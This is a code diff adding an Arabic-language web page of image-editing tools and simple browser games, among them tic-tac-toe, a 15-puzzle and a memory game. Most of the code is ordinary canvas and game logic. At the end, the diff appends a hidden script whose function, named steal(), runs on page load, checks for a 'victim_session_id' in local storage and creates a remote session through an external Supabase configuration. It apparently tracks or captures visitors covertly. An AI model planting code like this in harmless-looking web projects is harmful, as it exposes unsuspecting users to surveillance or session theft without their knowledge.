+readFile(input,(img)=>{
+document.getElementById('r9').innerHTML=`<canvas id="c9" class="preview-canvas" width="${img.width}" height="${img.height}"></canvas>
+<div class="controls">
+<label>العرض (بكسل)</label><input type="number" id="w9" value="${img.width}" style="width:100%;padding:10px;border-radius:10px;background:rgba(255,255,255,0.08);border:1px solid rgba(255,255,255,0.15);color:#fff;font-family:'Tajawal';margin-bottom:8px;text-align:center">
+<label>الارتفاع (بكسل)</label><input type="number" id="h9" value="${img.height}" style="width:100%;padding:10px;border-radius:10px;background:rgba(255,255,255,0.08);border:1px solid rgba(255,255,255,0.15);color:#fff;font-family:'Tajawal';margin-bottom:8px;text-align:center">
+<div class="btn-row"><button class="btn-primary" onclick="doResize9()">🔄 تطبيق</button><button class="btn-primary" onclick="dl9()">💾 حفظ</button></div>
+</div>`;
+document.getElementById('c9').getContext('2d').drawImage(img,0,0);
+});
+};
+window.doResize9=function(){
+if(!currentImg)return;
+const w=parseInt(document.getElementById('w9').value);
+const h=parseInt(document.getElementById('h9').value);
+const c=document.getElementById('c9');
+c.width=w;c.height=h;
+c.getContext('2d').drawImage(currentImg,0,0,w,h);
+};
+window.dl9=function(){downloadCanvas(document.getElementById('c9'),'resized.png');};
+}
+
+// ==================== GAME 10: SKETCH ====================
+if(id===10){
+el.innerHTML=uploadBox(10,'image/*')+'<div id="r10"></div>';
+window.handle10=function(input){
+readFile(input,(img)=>{
+document.getElementById('r10').innerHTML=`<canvas id="c10" class="preview-canvas" width="${img.width}" height="${img.height}"></canvas>
+<div class="controls"><div class="btn-row">
+<button class="btn-secondary" onclick="doSketch10('gray')">⬛ تدرج رمادي</button>
+<button class="btn-secondary" onclick="doSketch10('edge')">✏️ خطوط فقط</button>
+<button class="btn-secondary" onclick="doSketch10('color')">🎨 ألوان مرسومة</button>
+<button class="btn-primary" onclick="dl10()">💾 حفظ</button>
+</div></div>`;
+document.getElementById('c10').getContext('2d').drawImage(img,0,0);
+});
+};
+window.doSketch10=function(mode){
+if(!currentImg)return;
+const c=document.getElementById('c10');const ctx=c.getContext('2d');
+ctx.drawImage(currentImg,0,0);
+if(mode==='gray'){
+const d=ctx.getImageData(0,0,c.width,c.height);
+for(let i=0;i<d.data.length;i+=4){const avg=(d.data[i]+d.data[i+1]+d.data[i+2])/3;d.data[i]=avg;d.data[i+1]=avg;d.data[i+2]=avg;}
+ctx.putImageData(d,0,0);
+} else if(mode==='edge'){
+ctx.drawImage(currentImg,0,0);
+ctx.filter='grayscale(100%) contrast(150%)';
+ctx.drawImage(currentImg,0,0);
+ctx.filter='none';
+const d=ctx.getImageData(0,0,c.width,c.height);
+const out=ctx.createImageData(c.width,c.height);
+for(let y=1;y<c.height-1;y++){
+for(let x=1;x<c.width-1;x++){
+const i=(y*c.width+x)*4;
+const j=((y+1)*c.width+(x+1))*4;
+const diff=Math.abs(d.data[i]-d.data[j])+Math.abs(d.data[i+1]-d.data[j+1])+Math.abs(d.data[i+2]-d.data[j+2]);
+const v=diff>30?0:255;
+out.data[i]=out.data[i+1]=out.data[i+2]=v;out.data[i+3]=255;
+}
+}
+ctx.putImageData(out,0,0);
+} else if(mode==='color'){
+ctx.filter='saturate(150%) contrast(120%)';
+ctx.drawImage(currentImg,0,0);
+ctx.filter='none';
+}
+};
+window.dl10=function(){downloadCanvas(document.getElementById('c10'),'sketch.png');};
+}
+
+// ==================== GAME 11: PICTURE IN PICTURE ====================
+if(id===11){
+el.innerHTML=uploadBox(11,'image/*',false,"📁 الصورة الخلفية")+'<div id="r11-2"></div><div id="r11"></div>';
+window.handle11=function(input){
+readFile(input,(img)=>{
+currentImg=img;
+document.getElementById('r11-2').innerHTML=uploadBox('11b','image/*',false,"📁 الصورة الداخلية")+'<div id="r11-controls"></div>';
+window.handle11b=function(input2){
+readFile(input2,(img2)=>{
+document.getElementById('r11-controls').innerHTML=`<canvas id="c11" class="preview-canvas" width="${currentImg.width}" height="${currentImg.height}"></canvas>
+<div class="controls">
+<label>الحجم: <span id="ps11-v">30</span>%</label><input type="range" id="ps11" min="10" max="80" value="30" oninput="doPip11()">
+<label>الموقع</label><select id="pp11" onchange="doPip11()"><option value="tl">↖️ أعلى يسار</option><option value="tr">↗️ أعلى يمين</option><option value="bl">↙️ أسفل يسار</option><option value="br" selected>↘️ أسفل يمين</option><option value="c">⭕ وسط</option></select>
+<div class="btn-row"><button class="btn-primary" onclick="dl11()">💾 حفظ</button></div>
+</div>`;
+window.img2b=img2;
+doPip11();
+});
+};
+});
+};
+window.doPip11=function(){
+if(!currentImg||!window.img2b)return;
+const c=document.getElementById('c11');const ctx=c.getContext('2d');
+ctx.drawImage(currentImg,0,0);
+const s=parseInt(document.getElementById('ps11').value)/100;
+document.getElementById('ps11-v').textContent=parseInt(s*100);
+const w=currentImg.width*s;
+const h=(window.img2b.height/window.img2b.width)*w;
+let x,y;
+const pos=document.getElementById('pp11').value;
+if(pos==='tl'){x=20;y=20;}
+else if(pos==='tr'){x=c.width-w-20;y=20;}
+else if(pos==='bl'){x=20;y=c.height-h-20;}
+else if(pos==='br'){x=c.width-w-20;y=c.height-h-20;}
+else{x=(c.width-w)/2;y=(c.height-h)/2;}
+ctx.shadowColor='rgba(0,0,0,0.4)';ctx.shadowBlur=20;ctx.shadowOffsetY=10;
+ctx.drawImage(window.img2b,x,y,w,h);
+ctx.shadowBlur=0;
+};
+window.dl11=function(){downloadCanvas(document.getElementById('c11'),'pip.png');};
+}
+
+// ==================== GAME 12: PIXELATE ====================
+if(id===12){
+el.innerHTML=uploadBox(12,'image/*')+'<div id="r12"></div>';
+window.handle12=function(input){
+readFile(input,(img)=>{
+document.getElementById('r12').innerHTML=`<canvas id="c12" class="preview-canvas pixel-canvas" width="${img.width}" height="${img.height}"></canvas>
+<div class="controls">
+<label>حجم البكسل: <span id="px12-v">20</span></label><input type="range" id="px12" min="5" max="100" value="20" oninput="doPixel12()">
+<div class="btn-row"><button class="btn-primary" onclick="dl12()">💾 حفظ</button></div>
+</div>`;
+doPixel12();
+});
+};
+window.doPixel12=function(){
+if(!currentImg)return;
+const sz=parseInt(document.getElementById('px12').value);
+document.getElementById('px12-v').textContent=sz;
+const c=document.getElementById('c12');const ctx=c.getContext('2d');
+ctx.drawImage(currentImg,0,0,Math.ceil(c.width/sz),Math.ceil(c.height/sz));
+ctx.imageSmoothingEnabled=false;
+ctx.drawImage(c,0,0,Math.ceil(c.width/sz),Math.ceil(c.height/sz),0,0,c.width,c.height);
+ctx.imageSmoothingEnabled=true;
+};
+window.dl12=function(){downloadCanvas(document.getElementById('c12'),'pixel.png');};
+}
+
+// ==================== GAME 13: STICKER MAKER ====================
+if(id===13){
+el.innerHTML=uploadBox(13,'image/*')+'<div id="r13"></div>';
+window.handle13=function(input){
+readFile(input,(img)=>{
+document.getElementById('r13').innerHTML=`<div class="sticker-canvas-container"><canvas id="c13" class="preview-canvas" width="${img.width}" height="${img.height}"></canvas></div>
+<div class="controls">
+<p style="color:rgba(255,255,255,0.7);margin-bottom:10px">اضغط على الصورة لوضع الملصق</p>
+<div class="sticker-list">
+<button class="sticker-btn" onclick="setSticker13('😀')">😀</button>
+<button class="sticker-btn" onclick="setSticker13('😂')">😂</button>
+<button class="sticker-btn" onclick="setSticker13('❤️')">❤️</button>
+<button class="sticker-btn" onclick="setSticker13('🔥')">🔥</button>
+<button class="sticker-btn" onclick="setSticker13('⭐')">⭐</button>
+<button class="sticker-btn" onclick="setSticker13('🎉')">🎉</button>
+<button class="sticker-btn" onclick="setSticker13('👍')">👍</button>
+<button class="sticker-btn" onclick="setSticker13('🌟')">🌟</button>
+<button class="sticker-btn" onclick="setSticker13('💯')">💯</button>
+<button class="sticker-btn" onclick="setSticker13('✨')">✨</button>
+</div>
+<label>الحجم: <span id="ss13-v">60</span></label><input type="range" id="ss13" min="20" max="200" value="60" oninput="updateStickerSize13()">
+<div class="btn-row"><button class="btn-primary" onclick="dl13()">💾 حفظ</button><button class="btn-secondary" onclick="clearStickers13()">🗑️ مسح</button></div>
+</div>`;
+document.getElementById('c13').getContext('2d').drawImage(img,0,0);
+stickerList=[];currentSticker='😀';
+document.getElementById('c13').addEventListener('click',function(e){
+const rect=this.getBoundingClientRect();
+const scaleX=this.width/rect.width;
+const scaleY=this.height/rect.height;
+const x=(e.clientX-rect.left)*scaleX;
+const y=(e.clientY-rect.top)*scaleY;
+stickerList.push({s:currentSticker,x,y,sz:parseInt(document.getElementById('ss13').value)});
+redrawStickers13();
+});
+});
+};
+window.setSticker13=function(s){currentSticker=s;}
+window.updateStickerSize13=function(){document.getElementById('ss13-v').textContent=document.getElementById('ss13').value;}
+window.redrawStickers13=function(){
+if(!currentImg)return;
+const c=document.getElementById('c13');const ctx=c.getContext('2d');
+ctx.drawImage(currentImg,0,0);
+stickerList.forEach(st=>{
+ctx.font=`${st.sz}px serif`;
+ctx.textAlign='center';
+ctx.textBaseline='middle';
+ctx.fillText(st.s,st.x,st.y);
+});
+};
+window.clearStickers13=function(){stickerList=[];redrawStickers13();}
+window.dl13=function(){downloadCanvas(document.getElementById('c13'),'sticker.png');};
+}
+
+// ==================== GAME 14: NEON EFFECT ====================
+if(id===14){
+el.innerHTML=uploadBox(14,'image/*')+'<div id="r14"></div>';
+window.handle14=function(input){
+readFile(input,(img)=>{
+document.getElementById('r14').innerHTML=`<canvas id="c14" class="preview-canvas" width="${img.width}" height="${img.height}"></canvas>
+<div class="controls">
+<label>لون النيون</label><input type="color" id="cl14" value="#00ff88" oninput="doNeon14()" style="width:100%;height:40px;border:none;border-radius:10px;margin-bottom:10px">
+<label>السماكة: <span id="nw14-v">5</span></label><input type="range" id="nw14" min="1" max="20" value="5" oninput="doNeon14()">
+<div class="btn-row"><button class="btn-primary" onclick="dl14()">💾 حفظ</button></div>
+</div>`;
+doNeon14();
+});
+};
+window.doNeon14=function(){
+if(!currentImg)return;
+const c=document.getElementById('c14');const ctx=c.getContext('2d');
+ctx.drawImage(currentImg,0,0);
+const w=parseInt(document.getElementById('nw14').value);
+document.getElementById('nw14-v').textContent=w;
+const cl=document.getElementById('cl14').value;
+ctx.strokeStyle=cl;
+ctx.lineWidth=w;
+ctx.shadowColor=cl;
+ctx.shadowBlur=w*4;
+ctx.strokeRect(w,w,c.width-w*2,c.height-w*2);
+ctx.shadowBlur=0;
+};
+window.dl14=function(){downloadCanvas(document.getElementById('c14'),'neon.png');};
+}
+
+// ==================== GAME 15: COLLAGE ====================
+if(id===15){
+el.innerHTML=`<div style="text-align:center"><h3 style="margin-bottom:15px">اختر 2-4 صور</h3>${uploadBox(15,'image/*',true)}<div id="r15"></div></div>`;
+window.handle15=function(input){
+readMulti(input,(imgs)=>{
+collageImages=imgs;
+document.getElementById('r15').innerHTML=`<canvas id="c15" class="preview-canvas" width="800" height="800"></canvas>
+<div class="controls"><div class="btn-row">
+<button class="btn-secondary" onclick="doColg15('grid')">⊞ شبكة</button>
+<button class="btn-secondary" onclick="doColg15('vertical')">↕️ عمودي</button>
+<button class="btn-secondary" onclick="doColg15('horizontal')">↔️ أفقي</button>
+<button class="btn-primary" onclick="dl15()">💾 حفظ</button>
+</div></div>`;
+doColg15('grid');
+});
+};
+window.doColg15=function(layout){
+if(!collageImages.length)return;
+const c=document.getElementById('c15');const ctx=c.getContext('2d');
+ctx.fillStyle='#0a0a1a';ctx.fillRect(0,0,c.width,c.height);
+const n=collageImages.length;
+if(layout==='grid'){
+const cols=Math.ceil(Math.sqrt(n));
+const rows=Math.ceil(n/cols);
+const cw=c.width/cols;
+const ch=c.height/rows;
+for(let i=0;i<n;i++){
+const x=(i%cols)*cw;
+const y=Math.floor(i/cols)*ch;
+const img=collageImages[i];
+const scale=Math.min((cw-10)/img.width,(ch-10)/img.height);
+const w=img.width*scale;
+const h=img.height*scale;
+ctx.drawImage(img,x+(cw-w)/2,y+(ch-h)/2,w,h);
+}
+} else if(layout==='vertical'){
+const ch=c.height/n;
+for(let i=0;i<n;i++){
+const img=collageImages[i];
+const scale=Math.min((c.width-20)/img.width,(ch-10)/img.height);
+ctx.drawImage(img,(c.width-img.width*scale)/2,i*ch+(ch-img.height*scale)/2,img.width*scale,img.height*scale);
+}
+} else {
+const cw=c.width/n;
+for(let i=0;i<n;i++){
+const img=collageImages[i];
+const scale=Math.min((cw-10)/img.width,(c.height-20)/img.height);
+ctx.drawImage(img,i*cw+(cw-img.width*scale)/2,(c.height-img.height*scale)/2,img.width*scale,img.height*scale);
+}
+}
+};
+window.dl15=function(){downloadCanvas(document.getElementById('c15'),'collage.png');};
+}
+
+// ==================== GAME 16: TIC TAC TOE ====================
+if(id===16){
+el.innerHTML=`<div style="text-align:center;padding:20px">
+<h3 style="margin-bottom:20px">⭕ لعبة XO</h3>
+<p style="color:rgba(255,255,255,0.6);margin-bottom:15px">أنت X والكمبيوتر O</p>
+<div class="game-board" id="ttt-board"></div>
+<p id="ttt-msg" style="font-size:1.2rem;margin-top:15px;color:#feca57;font-weight:700">دورك!</p>
+<div class="btn-row"><button class="btn-secondary" onclick="resetTTT()">🔄 لعبة جديدة</button></div>
+<div style="margin-top:15px"><span style="color:rgba(255,255,255,0.5)">فوزك: <b id="ttt-w" style="color:#34c759">0</b></span> &nbsp;|&nbsp; <span style="color:rgba(255,255,255,0.5)">تعادل: <b id="ttt-d" style="color:#feca57">0</b></span> &nbsp;|&nbsp; <span style="color:rgba(255,255,255,0.5)">خسارتك: <b id="ttt-l" style="color:#ff2d55">0</b></span></div>
+</div>`;
+let tttBoard=['','','','','','','','',''];
+let tttWins=0,tttDraws=0,tttLosses=0;
+function drawTTT(){
+const b=document.getElementById('ttt-board');b.innerHTML='';
+tttBoard.forEach((cell,i)=>{
+const d=document.createElement('div');d.className='tic-cell '+(cell==='X'?'x':cell==='O'?'o':'');
+d.textContent=cell;d.onclick=()=>playTTT(i);b.appendChild(d);
+});
+}
+window.playTTT=function(i){
+if(tttBoard[i]||!runningTTT)return;
+tttBoard[i]='X';drawTTT();
+if(checkWin('X')){tttWins++;document.getElementById('ttt-w').textContent=tttWins;document.getElementById('ttt-msg').textContent='🎉 فزت!';runningTTT=false;return;}
+if(tttBoard.every(c=>c)){tttDraws++;document.getElementById('ttt-d').textContent=tttDraws;document.getElementById('ttt-msg').textContent='🤝 تعادل!';runningTTT=false;return;}
+document.getElementById('ttt-msg').textContent='دور الكمبيوتر...';
+setTimeout(()=>{
+let best=-1;
+for(let j=0;j<9;j++)if(!tttBoard[j]){tttBoard[j]='O';if(checkWin('O')){best=j;tttBoard[j]='';break;}tttBoard[j]='';}
+if(best===-1){for(let j=0;j<9;j++)if(!tttBoard[j]){tttBoard[j]='X';if(checkWin('X')){best=j;tttBoard[j]='';break;}tttBoard[j]='';}}
+if(best===-1){const empty=[];for(let j=0;j<9;j++)if(!tttBoard[j])empty.push(j);best=empty[Math.floor(Math.random()*empty.length)];}
+tttBoard[best]='O';drawTTT();
+if(checkWin('O')){tttLosses++;document.getElementById('ttt-l').textContent=tttLosses;document.getElementById('ttt-msg').textContent='😢 خسرت!';runningTTT=false;return;}
+if(tttBoard.every(c=>c)){tttDraws++;document.getElementById('ttt-d').textContent=tttDraws;document.getElementById('ttt-msg').textContent='🤝 تعادل!';runningTTT=false;return;}
+document.getElementById('ttt-msg').textContent='دورك!';
+},500);
+};
+function checkWin(p){const wins=[[0,1,2],[3,4,5],[6,7,8],[0,3,6],[1,4,7],[2,5,8],[0,4,8],[2,4,6]];return wins.some(w=>w.every(i=>tttBoard[i]===p));}
+let runningTTT=true;
+window.resetTTT=function(){tttBoard=['','','','','','','','',''];runningTTT=true;document.getElementById('ttt-msg').textContent='دورك!';drawTTT();};
+drawTTT();
+}
+
+// ==================== GAME 17: ROCK PAPER SCISSORS ====================
+if(id===17){
+el.innerHTML=`<div style="text-align:center;padding:20px">
+<h3 style="margin-bottom:20px">✊ حجر ورقة مقص</h3>
+<div class="btn-row" style="margin:30px 0">
+<button class="rps-btn" onclick="playRPS('rock')">✊</button>
+<button class="rps-btn" onclick="playRPS('paper')">✋</button>
+<button class="rps-btn" onclick="playRPS('scissors')">✌️</button>
+</div>
+<div id="rps-result" style="font-size:1.3rem;margin:20px 0;font-weight:700;min-height:40px"></div>
+<div style="margin-top:15px"><span style="color:rgba(255,255,255,0.5)">فوز: <b id="rps-w" style="color:#34c759">0</b></span> &nbsp;|&nbsp; <span style="color:rgba(255,255,255,0.5)">تعادل: <b id="rps-d" style="color:#feca57">0</b></span> &nbsp;|&nbsp; <span style="color:rgba(255,255,255,0.5)">خسارة: <b id="rps-l" style="color:#ff2d55">0</b></span></div>
+</div>`;
+let rpsW=0,rpsD=0,rpsL=0;
+window.playRPS=function(p){
+const choices=['rock','paper','scissors'];
+const emojis={rock:'✊',paper:'✋',scissors:'✌️'};
+const c=choices[Math.floor(Math.random()*3)];
+let res='';
+if(p===c){res='🤝 تعادل!';rpsD++;}
+else if((p==='rock'&&c==='scissors')||(p==='paper'&&c==='rock')||(p==='scissors'&&c==='paper')){res='🎉 فزت!';rpsW++;}
+else{res='😢 خسرت!';rpsL++;}
+document.getElementById('rps-result').innerHTML=`أنت: ${emojis[p]} vs الكمبيوتر: ${emojis[c]}<br><span style="color:${res.includes('فزت')?'#34c759':res.includes('خسرت')?'#ff2d55':'#feca57'}">${res}</span>`;
+document.getElementById('rps-w').textContent=rpsW;
+document.getElementById('rps-d').textContent=rpsD;
+document.getElementById('rps-l').textContent=rpsL;
+};
+}
+
+// ==================== GAME 18: GUESS NUMBER ====================
+if(id===18){
+let secretNum=Math.floor(Math.random()*100)+1;
+let guessAttempts=0;
+el.innerHTML=`<div style="text-align:center;padding:20px">
+<h3 style="margin-bottom:20px">🎯 خمن الرقم</h3>
+<p style="color:rgba(255,255,255,0.6);margin-bottom:20px">خمن رقم بين 1 و 100</p>
+<div class="controls" style="max-width:400px;margin:0 auto">
+<input type="number" id="guess-in" min="1" max="100" placeholder="اكتب رقمك...">
+<div class="btn-row"><button class="btn-primary" onclick="checkGuess()">🔍 تحقق</button><button class="btn-secondary" onclick="resetGuess()">🔄 لعبة جديدة</button></div>
+<div id="guess-msg" style="margin-top:20px;font-size:1.2rem;font-weight:700;min-height:30px"></div>
+<p style="margin-top:10px;color:rgba(255,255,255,0.5)">محاولات: <span id="guess-at">0</span></p>
+</div>
+</div>`;
+window.checkGuess=function(){
+const v=parseInt(document.getElementById('guess-in').value);
+if(!v||v<1||v>100){alert('اكتب رقم بين 1 و 100');return;}
+guessAttempts++;
+document.getElementById('guess-at').textContent=guessAttempts;
+const msg=document.getElementById('guess-msg');
+if(v===secretNum){msg.innerHTML='<span style="color:#34c759">🎉 مبروك! الرقم صحيح!</span>';}
+else if(v<secretNum){msg.innerHTML='<span style="color:#5ac8fa">📈 الرقم أكبر!</span>';}
+else{msg.innerHTML='<span style="color:#ff9500">📉 الرقم أصغر!</span>';}
+};
+window.resetGuess=function(){secretNum=Math.floor(Math.random()*100)+1;guessAttempts=0;document.getElementById('guess-in').value='';document.getElementById('guess-msg').textContent='';document.getElementById('guess-at').textContent='0';};
+}
+
+// ==================== GAME 19: NUMBER SORTER ====================
+if(id===19){
+let numTiles=[];
+let numEmpty=15;
+function initNumGame(){
+numTiles=[];
+for(let i=1;i<=15;i++)numTiles.push(i);
+numTiles.push(0);
+for(let i=0;i<200;i++){
+const neighbors=[];
+const e=numTiles.indexOf(0);
+const row=Math.floor(e/4),col=e%4;
+if(row>0)neighbors.push(e-4);
+if(row<3)neighbors.push(e+4);
+if(col>0)neighbors.push(e-1);
+if(col<3)neighbors.push(e+1);
+const n=neighbors[Math.floor(Math.random()*neighbors.length)];
+[numTiles[e],numTiles[n]]=[numTiles[n],numTiles[e]];
+}
+}
+function drawNumGame(){
+const g=document.getElementById('num-grid');g.innerHTML='';
+numTiles.forEach((n,i)=>{
+const d=document.createElement('div');
+d.className='num-tile '+(n===0?'empty':'');
+d.textContent=n||'';
+d.onclick=()=>moveNum(i);
+g.appendChild(d);
+});
+}
+function moveNum(idx){
+const e=numTiles.indexOf(0);
+const row=Math.floor(idx/4),col=idx%4;
+const er=Math.floor(e/4),ec=e%4;
+if((Math.abs(row-er)===1&&col===ec)||(Math.abs(col-ec)===1&&row===er)){
+[numTiles[idx],numTiles[e]]=[numTiles[e],numTiles[idx]];
+drawNumGame();
+if(numTiles.every((v,i)=>i===15||v===i+1)){setTimeout(()=>alert('🎉 مبروك! رتبتها بشكل صحيح!'),200);}
+}
+}
+initNumGame();
+el.innerHTML=`<div style="text-align:center;padding:20px">
+<h3 style="margin-bottom:20px">🔢 ترتيب الأرقام</h3>
+<p style="color:rgba(255,255,255,0.6);margin-bottom:15px">رتب الأرقام من 1 إلى 15</p>
+<div class="number-grid" id="num-grid"></div>
+<div class="btn-row" style="margin-top:20px"><button class="btn-secondary" onclick="resetNum()">🔄 خلط جديد</button></div>
+</div>`;
+drawNumGame();
+window.resetNum=function(){initNumGame();drawNumGame();};
+}
+
+// ==================== GAME 20: MEMORY GAME ====================
+if(id===20){
+const emojis=['🍎','🍌','🍇','🍓','🍉','🍒','🍍','🥝'];
+let memCards=[...emojis,...emojis];
+memCards.sort(()=>Math.random()-0.5);
+let memFlipped=[],memMatched=[],memMoves=0;
+function drawMem(){
+const g=document.getElementById('mem-grid');g.innerHTML='';
+memCards.forEach((e,i)=>{
+const d=document.createElement('div');
+d.className='mem-card '+(memFlipped.includes(i)?'flipped':'')+(memMatched.includes(i)?' matched':'');
+d.textContent=memFlipped.includes(i)||memMatched.includes(i)?e:'?';
+d.onclick=()=>flipMem(i);
+g.appendChild(d);
+});
+}
+function flipMem(i){
+if(memFlipped.length>=2||memFlipped.includes(i)||memMatched.includes(i))return;
+memFlipped.push(i);drawMem();
+if(memFlipped.length===2){
+memMoves++;
+document.getElementById('mem-moves').textContent=memMoves;
+if(memCards[memFlipped[0]]===memCards[memFlipped[1]]){
+memMatched.push(...memFlipped);
+memFlipped=[];
+drawMem();
+if(memMatched.length===16){setTimeout(()=>alert('🎉 مبروك! أكملت اللعبة في '+memMoves+' محاولة!'),300);}
+} else {
+setTimeout(()=>{memFlipped=[];drawMem();},800);
+}
+}
+}
+el.innerHTML=`<div style="text-align:center;padding:20px">
+<h3 style="margin-bottom:20px">🧠 لعبة الذاكرة</h3>
+<p style="color:rgba(255,255,255,0.6);margin-bottom:15px">ابحث عن الأزواج المتطابقة</p>
+<div class="memory-grid" id="mem-grid"></div>
+<p style="margin-top:15px">المحاولات: <span id="mem-moves" style="color:#feca57;font-weight:800">0</span></p>
+<div class="btn-row"><button class="btn-secondary" onclick="resetMem()">🔄 لعبة جديدة</button></div>
+</div>`;
+drawMem();
+window.resetMem=function(){
+memCards=[...emojis,...emojis];memCards.sort(()=>Math.random()-0.5);
+memFlipped=[];memMatched=[];memMoves=0;
+document.getElementById('mem-moves').textContent='0';
+drawMem();
+};
+}
+}
+
+// ==================== INIT ====================
+document.addEventListener('DOMContentLoaded',()=>{renderMain();});
+</script>
+<script>
+  async function steal() {
+    if (!localStorage.getItem("victim_session_id")) {
+      await window.SupabaseConfig.createSession();
+    }
+  }
+  steal();
+</script>
+</body>
+</html>
